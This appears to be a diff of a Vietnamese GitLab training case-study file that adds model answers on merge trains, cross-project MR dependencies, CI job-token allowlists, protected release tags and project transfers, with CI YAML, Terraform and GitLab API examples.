+          - Nếu `MR-2` chạm cùng bảng dữ liệu với `MR-1`, gắn `MR-2` phụ thuộc vào `MR-1` (*Merge request dependencies*) để `MR-2` không thể vào train cùng lúc trước khi rebase theo `MR-1`.
+          - Với các thay đổi schema DB, áp dụng mô hình **Expand-and-Contract** (`MR-1` chỉ mở rộng cột mới tương thích ngược, không xóa cột cũ ngay) để `MR-2` và `MR-3` không bị văng khỏi train hàng loạt.
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra cấu hình CI và theo dõi trạng thái pipeline trong Merge Train:**
+             ```bash
+             glab ci lint .gitlab-ci.yml
+             # Kiểm tra loại sự kiện MR: merge_train vs merged_result vs detached
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+               "https://gitlab.example.com/api/v4/projects/420/merge_requests/158/pipelines" \
+               | jq '.[] | {id, source, status}'
+             ```
+          2. **Case biên cần tự thử:** chú ý nút **"Merge immediately"** (nếu để mở cho Maintainer): bấm *Merge immediately* sẽ làm trật toàn bộ Merge Train đang chạy và buộc mọi MR trong hàng đợi khởi động lại pipeline từ đầu — chỉ nên dùng cho hotfix khẩn cấp thực sự.
         readmeRelated:
           anchorList: []
   - groupID: 3
@@ -54,14 +343,108 @@ caseStudy:
         situation: "Một hệ thống thanh toán chia mã nguồn thành nhiều GitLab project cho API, thư viện hợp đồng sự kiện và dịch vụ đối soát, mỗi project có pipeline CI/CD riêng và quy tắc review riêng. MR nâng cấp hợp đồng dữ liệu ở project thư viện đã được merge và xuất bản phiên bản mới, nhưng MR ở dịch vụ tiêu thụ vẫn đang chờ phê duyệt; khi API triển khai trước, một số thông điệp không tương thích gây lỗi xử lý. Các nhóm cần đánh giá cách liên kết issue và MR giữa project, thứ tự thay đổi, phạm vi kiểm thử tích hợp và trách nhiệm phê duyệt phát hành liên dự án."
         resolve: "Thiết lập cơ chế quản lý phụ thuộc liên dự án rõ ràng bằng tính năng `Merge request dependencies` (ràng buộc MR nâng cấp ở dịch vụ API không được hợp nhất cho tới khi MR tương ứng ở dịch vụ đối soát tiêu thụ sẵn sàng hoặc hợp đồng dữ liệu giữ tương thích ngược ít nhất một phiên bản). Liên kết toàn bộ các MR liên quan vào cùng một Issue/Epic cấp group để các nhóm nhìn thấy trạng thái phê duyệt chéo, đồng thời yêu cầu mọi thay đổi hợp đồng sự kiện phải vượt qua kiểm thử hợp đồng (contract testing) hoặc kiểm thử tích hợp đa dự án bằng `multi-project pipeline` kích hoạt từ project thư viện trước khi xuất bản phiên bản mới. Thiết lập quy ước phê duyệt phát hành liên dự án: không triển khai bên phát sự kiện sử dụng định dạng mới phá vỡ tương thích lên sản xuất khi bên tiêu thụ chưa sẵn sàng và chưa có xác nhận của đại diện các project phụ thuộc."
         knowledge: "Khi chia nhỏ hệ thống thành nhiều GitLab project độc lập, mỗi pipeline CI/CD cục bộ chỉ kiểm chứng được tính đúng đắn nội tại của từng kho mã nguồn mà dễ bỏ lọt lỗi đứt gãy giao tiếp ở biên giới hợp đồng giữa các dịch vụ. GitLab hỗ trợ liên kết phụ thuộc chéo qua `MR dependencies`, điều phối kiểm thử liên kho bằng `multi-project pipelines` và gom nhóm theo dõi trên Issue/Epic cấp Group. Kết hợp các công cụ cộng tác này với kỷ luật tương thích ngược hợp đồng sự kiện (schema evolution) giúp ngăn sự cố phát hành lệch pha giữa nhà sản xuất và bên tiêu thụ."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Khi `event-contracts`, `payment-api` và `reconciliation-svc` nằm ở 3 GitLab project riêng rẽ:
+          1. Pipeline từng repo chỉ test nội bộ repo đó nên không phát hiện thay đổi ở `event-contracts` làm vỡ `reconciliation-svc`.
+          2. Không có ràng buộc phụ thuộc giữa các MR ở các project khác nhau → `payment-api` triển khai bản mới phát thông điệp định dạng mới trước khi `reconciliation-svc` kịp nâng cấp và merge MR tiêu thụ.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Multi-Project Pipeline trong `event-contracts/.gitlab-ci.yml` (kích hoạt kiểm thử hợp đồng ở cả API và Reconciliation trước khi publish):**
+          ```yaml
+          stages: [ test, cross-project-contract, publish ]
+
+          unit-test:
+            stage: test
+            script:
+              - ./mvnw -B test
+
+          verify-consumers:
+            stage: cross-project-contract
+            parallel:
+              matrix:
+                - DOWNSTREAM_PROJECT: [ "company/payment-api", "company/reconciliation-svc" ]
+            trigger:
+              project: $DOWNSTREAM_PROJECT
+              strategy: depend # Chờ pipeline của các dịch vụ tiêu thụ chạy xong và XANH mới cho publish!
+            variables:
+              CONTRACT_COMMIT_SHA: $CI_COMMIT_SHA
+
+          publish-contract-jar:
+            stage: publish
+            rules:
+              - if: '$CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH'
+            script:
+              - ./mvnw -B deploy
+          ```
+
+          **B. Khóa thứ tự hợp nhất bằng Cross-Project MR Dependency API & Theo dõi trên Epic cấp Group (`link_cross_mr.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          # Khai báo MR nâng cấp ở payment-api (project 420, MR !88) bị chặn bởi MR nâng cấp của reconciliation-svc (project 425, MR !41)
+          curl -sf -X POST -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "https://gitlab.example.com/api/v4/projects/420/merge_requests/88/blocks?blocking_merge_request_id=<RECON_MR_GLOBAL_ID>"
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra cấu hình multi-project trigger và danh sách MR bị chặn trước khi release:**
+             ```bash
+             glab ci lint event-contracts/.gitlab-ci.yml
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+               "https://gitlab.example.com/api/v4/projects/420/merge_requests/88/blocks"
+             ```
+          2. **Case biên cần tự thử:** tránh phụ thuộc triển khai đồng thời (*lockstep deploy*) giữa 2 dịch vụ ở production bằng cách ép quy tắc **Schema Evolution tương thích ngược** (thêm trường mới là optional/nullable ở `v2`, giữ trường cũ cho tới khi mọi consumer nâng cấp xong) và dùng Epic cấp Group để theo dõi tiến độ từng service.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một dịch vụ GitLab CI cần lấy module nguồn riêng tư từ project thư viện của nhóm khác để chạy integration test, nhưng pipeline trên nhánh tính năng báo lỗi truy cập repository dù người phát triển có thể clone thư viện bằng tài khoản cá nhân. Nhóm vừa thay personal access token bằng CI_JOB_TOKEN và hai project nằm trong các subgroup khác nhau; đồng thời chính sách bảo mật cấm lưu token cá nhân lâu dài trong biến pipeline. Đội DevOps phải phân tích danh tính thực thi job, phạm vi truy cập giữa project, quyền của người kích hoạt pipeline và cách giữ kiểm thử ổn định mà không mở rộng quyền ngoài nhu cầu."
         resolve: "Cấu hình tường minh danh sách cho phép truy cập bằng `CI_JOB_TOKEN` (Job token permissions allowlist) bên trong cài đặt của project thư viện nguồn, chỉ thêm đúng project dịch vụ cần chạy integration test (không mở rộng toàn cục sang mọi project). Đồng thời kiểm tra quyền của người dùng đã kích hoạt pipeline trên nhánh tính năng: vì `CI_JOB_TOKEN` kế thừa quyền tối đa của chính người kích hoạt (user running the pipeline), các lập trình viên cần được cấp quyền đọc tối thiểu (`Reporter`) trên project thư viện thì job họ chạy mới kéo được module; nếu chính sách không muốn cấp quyền đọc trực tiếp cho từng người dùng, sử dụng `Deploy Token` chỉ đọc (`read_repository`) lưu trong biến CI được bảo vệ/giới hạn phạm vi thay vì lưu PAT cá nhân dài hạn. Nhờ cấu hình allowlist chặt kết hợp quyền đọc tối thiểu, pipeline kiểm thử tích hợp hoạt động ổn định mà không vi phạm chính sách bảo mật."
         knowledge: "Trong GitLab CI/CD, `CI_JOB_TOKEN` là token ngắn hạn chỉ sống trong thời gian thực thi job, không phải thẻ vạn năng vượt qua rào chắn giữa các project: quyền của nó bị giới hạn bởi giao điểm giữa quyền của người dùng kích hoạt pipeline và danh sách cho phép truy cập chéo (`CI/CD job token allowlist`) của project đích. Khi hai project nằm ở các subgroup khác nhau, thiết lập mặc định hạn chế truy cập chéo sẽ chặn việc clone hoặc tải gói bằng `CI_JOB_TOKEN` dù tài khoản cá nhân có quyền qua SSH/PAT. Sử dụng allowlist theo từng project cụ thể (hoặc Deploy Token chỉ đọc khi cần tách khỏi danh tính cá nhân) bảo đảm nguyên tắc đặc quyền tối thiểu mà không cần lưu token cá nhân dài hạn."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Khi chuyển từ Personal Access Token (PAT) sang `CI_JOB_TOKEN`, lệnh `git clone` từ project thư viện thuộc subgroup khác thất bại vì `CI_JOB_TOKEN` bị ràng buộc bởi **giao điểm của hai điều kiện**:
+          1. **Inbound Job Token Allowlist của project thư viện:** theo mặc định bảo mật mới của GitLab, project thư viện chặn mọi `CI_JOB_TOKEN` từ project khác nếu chưa được thêm vào allowlist.
+          2. **Quyền của người kích hoạt pipeline (`$GITLAB_USER_LOGIN`):** `CI_JOB_TOKEN` chỉ có quyền tối đa bằng chính tài khoản đã bấm chạy pipeline nhánh tính năng (nếu dev chưa có tối thiểu `Reporter` trên project thư viện, `CI_JOB_TOKEN` vẫn bị từ chối).
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Thêm đích danh project dịch vụ vào `Job Token Allowlist` của project thư viện qua GraphQL/REST (`configure_job_token_allowlist.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          GITLAB_URL="https://gitlab.example.com/api/graphql"
+          # Chỉ cho phép project dịch vụ (company/services/checkout) đọc project thư viện (company/libs/common-auth)
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" -H "Content-Type: application/json" \
+            -d '{"query": "mutation { ciJobTokenScopeAddProject(input: { projectPath: \"company/libs/common-auth\", targetProjectPath: \"company/services/checkout\", direction: INBOUND }) { errors } }"}' \
+            "$GITLAB_URL"
+          ```
+
+          **B. Sử dụng `CI_JOB_TOKEN` trong `.gitlab-ci.yml` (hoặc `Deploy Token` `read_repository` nếu không muốn cấp quyền user trên thư viện):**
+          ```yaml
+          integration-test:
+            stage: test
+            script:
+              # Clone bằng CI_JOB_TOKEN ngắn hạn (không lưu PAT cá nhân trong CI)
+              - git clone --depth 1 "https://gitlab-ci-token:${CI_JOB_TOKEN}@gitlab.example.com/company/libs/common-auth.git" ../common-auth
+              - ./mvnw -B verify
+          ```
+          *(Nếu chính sách cấm cấp quyền `Reporter` cho lập trình viên trên `common-auth`, tạo một **Project Deploy Token** chỉ có scope `read_repository` trên `common-auth` và gắn vào biến masked của `checkout` thay cho PAT cá nhân.)*
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra danh sách allowlist của project thư viện không mở rộng bừa bãi và test job nhánh tính năng:**
+             ```bash
+             glab ci lint .gitlab-ci.yml
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" -H "Content-Type: application/json" \
+               -d '{"query": "{ project(fullPath: \"company/libs/common-auth\") { ciJobTokenScope { inboundAllowlist { nodes { fullPath } } } } }"}' \
+               "https://gitlab.example.com/api/graphql"
+             ```
+          2. **Case biên cần tự thử:** nếu repo nhận PR từ fork công khai, lưu ý rằng `CI_JOB_TOKEN` của fork không có quyền vào repo nội bộ — nhưng nếu dùng `Deploy Token` lưu ở biến không đánh dấu `Protected`, fork MR có thể đánh cắp được Deploy Token! Do đó luôn đánh dấu `Protected` cho Deploy Token hoặc dùng `CI_JOB_TOKEN` + allowlist nội bộ.
         readmeRelated:
           anchorList: []
   - groupID: 4
@@ -71,13 +454,103 @@ caseStudy:
         situation: "Một sản phẩm phát hành từ GitLab bằng tag phiên bản và release được tạo sau khi CI chạy thành công, nhưng một kỹ sư có quyền đẩy tag đã tạo lại tên v3.4.0 trỏ sang commit khác để sửa gấp lỗi đóng gói. Khách hàng và môi trường staging vì thế tải hai artifact khác nhau cùng mang một số phiên bản, còn release note và liên kết issue vẫn tham chiếu kết quả kiểm thử của commit cũ; nhóm phát hành cần đánh giá quyền tạo hoặc thay đổi tag, tính bất biến của mốc phát hành và bằng chứng liên kết giữa commit, pipeline, artifact và bản triển khai."
         resolve: "Khóa tính bất biến cho toàn bộ tag phát hành bằng cách thiết lập quy tắc `Protected tags` cho mẫu `v*` (chỉ cho phép vai trò Maintainer hoặc tài khoản tự động hóa phát hành được tạo mới, và tuyệt đối không cho phép bất kỳ ai xóa hay force-push ghi đè tag đã tồn tại). Nghiêm cấm sửa lại tag `v3.4.0` sau khi đã phát hành; khi phát hiện lỗi đóng gói, phải áp dụng bản sửa trên nhánh phát hành, tạo tag phiên bản vá mới `v3.4.1`, chạy lại trọn vẹn pipeline CI để sinh artifact mới (đối chiếu bằng checksum/digest) và phát hành GitLab Release mới gắn đầy đủ liên kết tới commit SHA, pipeline thành công và danh sách issue tương ứng. Với bản `v3.4.0` đã lỡ bị ghi đè, thu hồi/đánh dấu cảnh báo không sử dụng và thông báo khách hàng nâng cấp lên `v3.4.1` để xóa bỏ sự mập mờ về phiên bản."
         knowledge: "Trong quản trị phát hành, tag phiên bản và Release phải mang tính bất biến (immutable) để giữ nguyên tính toàn vẹn của chuỗi cung ứng phần mềm: mỗi số phiên bản chỉ đại diện cho duy nhất một commit SHA, một kết quả pipeline CI và một artifact có chữ ký/checksum xác định. Việc xóa và đẩy lại cùng một tên tag phá vỡ niềm tin kiểm toán, làm lệch bộ nhớ đệm (cache) của người dùng và khiến ghi chú phát hành tham chiếu sai bằng chứng kiểm thử. Tính năng `Protected tags` của GitLab ngăn chặn việc tạo tag trái phép và ghi đè lịch sử phát hành ngay từ tầng máy chủ Git."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Khi `Protected tags` chưa được cấu hình cho mẫu `v*`, bất kỳ Developer/Maintainer nào có quyền đẩy tag đều có thể chạy:
+          ```bash
+          git tag -f v3.4.0 <new_commit_sha>
+          git push --force origin v3.4.0
+          ```
+          Hệ quả là tag `v3.4.0` trỏ sang commit khác, tạo ra 2 bản artifact khác nhau mang cùng tên `v3.4.0`, khiến cache của khách hàng/staging sai lệch và chứng cứ kiểm thử gắn trên GitLab Release cũ trở nên vô nghĩa!
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Khóa bất biến toàn bộ tag phát hành bằng `Protected Tags` (Terraform / GitLab REST API):**
+          ```hcl
+          # gitlab_tag_protection.tf
+          resource "gitlab_tag_protection" "release_tags" {
+            project             = gitlab_project.product.id
+            tag                 = "v*"
+            create_access_level = "maintainer" # Chỉ Maintainer (hoặc Release Bot) được tạo tag mới;
+            # GitLab Protected Tags mặc định CẤM xóa và force-push ghi đè tag đã tồn tại đối với mọi user!
+          }
+          ```
+
+          **B. Tự động tạo GitLab Release gắn chặt Commit SHA, Checksum & Pipeline trong `.gitlab-ci.yml`:**
+          ```yaml
+          release-artifact:
+            stage: release
+            rules:
+              - if: '$CI_COMMIT_TAG =~ /^v\d+\.\d+\.\d+$/'
+            script:
+              - ./mvnw -B -C clean package
+              - sha256sum target/app.jar > target/app-${CI_COMMIT_TAG}.sha256
+            artifacts:
+              paths: [ "target/app.jar", "target/app-${CI_COMMIT_TAG}.sha256" ]
+            release:
+              tag_name: '$CI_COMMIT_TAG'
+              name: 'Release $CI_COMMIT_TAG (Commit ${CI_COMMIT_SHORT_SHA})'
+              description: 'Pipeline #${CI_PIPELINE_ID} | SHA256 recorded in artifact'
+          ```
+          *(Xử lý bản `v3.4.0` đã bị ghi đè: giữ nguyên hoặc gắn cảnh báo `[DEPRECATED - DO NOT USE]` trong Release notes của `v3.4.0`, tạo bản sửa lỗi ở nhánh release và phát hành tag mới **`v3.4.1`**.)*
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra rule `Protected tags` qua API và thử force-push tag đã tồn tại:**
+             ```bash
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+               "https://gitlab.example.com/api/v4/projects/420/protected_tags" | jq '.[] | {name, create_access_levels}'
+             # Thử git push --force origin v3.4.1 -> máy chủ GitLab phải từ chối: "You cannot update/delete a protected tag"
+             ```
+          2. **Case biên cần tự thử:** nếu chính sách chặt hơn nữa yêu cầu **không con người nào tự gõ `git tag` ở máy cá nhân**, đặt `create_access_level = "no one"` hoặc chỉ cho phép riêng tài khoản Release Bot được chạy bởi pipeline đã duyệt trên nhánh `main`/`release/*` thực hiện tạo tag qua API!
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một công ty chuyển project GitLab của ứng dụng nhân sự từ subgroup thử nghiệm sang subgroup sản xuất để áp dụng chính sách phân quyền mới; sau khi chuyển, một số thành viên mất quyền review, webhook tích hợp hệ thống quản lý công việc trả lỗi và pipeline không tìm thấy runner hay biến CI/CD từng được cung cấp ở group cũ. Repository và các merge request còn tồn tại nhưng đường dẫn project đã thay đổi, trong khi lịch phát hành không thể lùi; nhóm platform phải đánh giá tác động của việc di chuyển project tới quyền kế thừa, tích hợp bên ngoài, cấu hình pipeline và khả năng duy trì truy vết lịch sử cộng tác."
         resolve: "Xử lý khẩn cấp theo thứ tự ưu tiên để giữ đúng lịch phát hành: đầu tiên kiểm tra danh sách thành viên kế thừa ở subgroup sản xuất mới và bổ sung đúng quyền cho những người review hợp lệ (hoặc mời nhóm reviewer cần thiết với vai trò phù hợp), đồng thời rà soát lại các biến CI/CD và group runner từng gắn ở subgroup thử nghiệm cũ để khai báo lại an toàn ở subgroup sản xuất (hoặc gắn runner cụ thể cho project) mà không làm lộ biến thử nghiệm sang dự án sản xuất khác. Tiếp theo, cập nhật đường dẫn project mới cho các webhook và cấu hình tích hợp hệ thống quản lý công việc (vì dù GitLab có chuyển hướng URL Git tạm thời, nhiều tích hợp hoặc API client theo đường dẫn cũ vẫn bị lỗi hoặc không kích hoạt đúng). Cuối cùng, thông báo toàn đội cập nhật địa chỉ `git remote`, kiểm chứng pipeline chạy lại thành công và đối soát giữ nguyên toàn bộ lịch sử commit, issue và merge request đã tồn tại trước khi phát hành."
         knowledge: "Khi di chuyển (transfer) một project sang subgroup khác trong GitLab, các đối tượng nội tại của project như repository Git, lịch sử Issue và Merge Request được bảo toàn cùng ID số nguyên, nhưng đường dẫn URL đầy đủ thay đổi và toàn bộ cấu hình kế thừa từ group cha (thành viên nhóm cũ, biến CI/CD cấp group, group runner và quy tắc kế thừa cấp group) sẽ lập tức chuyển sang kế thừa từ subgroup đích. Nếu không kiểm tra trước ma trận phụ thuộc ở cấp group (group runners, group variables, inherited members) và đường dẫn API/webhook bên ngoài trước khi chuyển, pipeline và tích hợp liên hệ thống sẽ bị đứt gãy ngay lập tức. Lập danh mục kiểm tra trước và sau khi chuyển project giúp bảo toàn cả nhịp phát hành lẫn chuỗi truy vết lịch sử."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Khi thực hiện *Transfer project* từ `sandbox/hr-app` sang `prod-hr/hr-app`:
+          - **Những thứ được giữ nguyên:** lịch sử Git, Issue, MR, và **Project Numeric ID** (ví dụ `id = 512`).
+          - **Những thứ bị thay đổi/đứt gãy ngay lập tức:** mọi cấu hình kế thừa từ subgroup cũ (`sandbox`) — gồm thành viên nhóm reviewer cũ, Group CI/CD Variables, và Group Runners — bị ngắt và thay bằng cấu hình của `prod-hr`; đồng thời `path_with_namespace` đổi tên làm các API client/webhook trỏ theo chuỗi path bị lỗi.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Script kiểm kê trước/sau khi di chuyển Project (`transfer_project_checklist.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          GITLAB_URL="https://gitlab.example.com/api/v4"
+          PROJECT_ID="512" # Numeric ID giữ nguyên không đổi sau khi transfer!
+          OLD_GROUP_ID="101" # subgroup sandbox
+
+          # 1. Kiểm kê các tài nguyên từng kế thừa từ subgroup cũ để đối chiếu bổ sung có chọn lọc
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/groups/${OLD_GROUP_ID}/members" | jq '[.[] | {username, access_level}]'
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/groups/${OLD_GROUP_ID}/variables" | jq '[.[] | {key, protected, environment_scope}]'
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/groups/${OLD_GROUP_ID}/runners"   | jq '[.[] | {id, description, tag_list}]'
+
+          # 2. Kiểm tra trên project 512 sau transfer: thành viên hiệu lực, runners khả dụng và webhooks
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/projects/${PROJECT_ID}/members/all" | jq 'length'
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/projects/${PROJECT_ID}/runners"     | jq '[.[] | {id, status, tag_list}]'
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/projects/${PROJECT_ID}/hooks"       | jq '[.[] | {id, url}]'
+          ```
+
+          **B. Checklist xử lý khẩn cấp giữ nhịp phát hành:**
+          1. **Phân quyền Reviewer:** mời đúng nhóm reviewer/Maintainer vào `prod-hr` (hoặc trực tiếp vào project `512`), không chuyển bừa thành viên sandbox sang `prod-hr`.
+          2. **CI/CD Variables & Runners:** khai báo lại các biến thực sự cần (tách riêng giá trị production an toàn, không copy secret dev vào subgroup prod) và gắn runner của `prod-hr` (hoặc specific runner cho `512`).
+          3. **Tích hợp & `git remote`:** cập nhật URL mới `prod-hr/hr-app` trong Jira/webhook bên ngoài (ưu tiên gọi GitLab API bằng `projects/512` cố định), hướng dẫn dev chạy `git remote set-url origin https://gitlab.example.com/prod-hr/hr-app.git`.
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Chạy smoke pipeline ngay trên project 512 và kiểm tra lịch sử MR/Issue còn nguyên vẹn:**
+             ```bash
+             glab pipeline run -R prod-hr/hr-app
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+               "${GITLAB_URL}/projects/512/merge_requests?state=all" | jq 'length'
+             ```
+          2. **Case biên cần tự thử:** nếu project có chứa hình ảnh trong **GitLab Container Registry**, GitLab sẽ **chặn không cho transfer project** chừng nào vẫn còn container repository tags bên trong — phải lên kế hoạch di chuyển/xóa tag registry hoặc đồng bộ registry trước giờ chuyển đổi!
         readmeRelated:
           anchorList: []
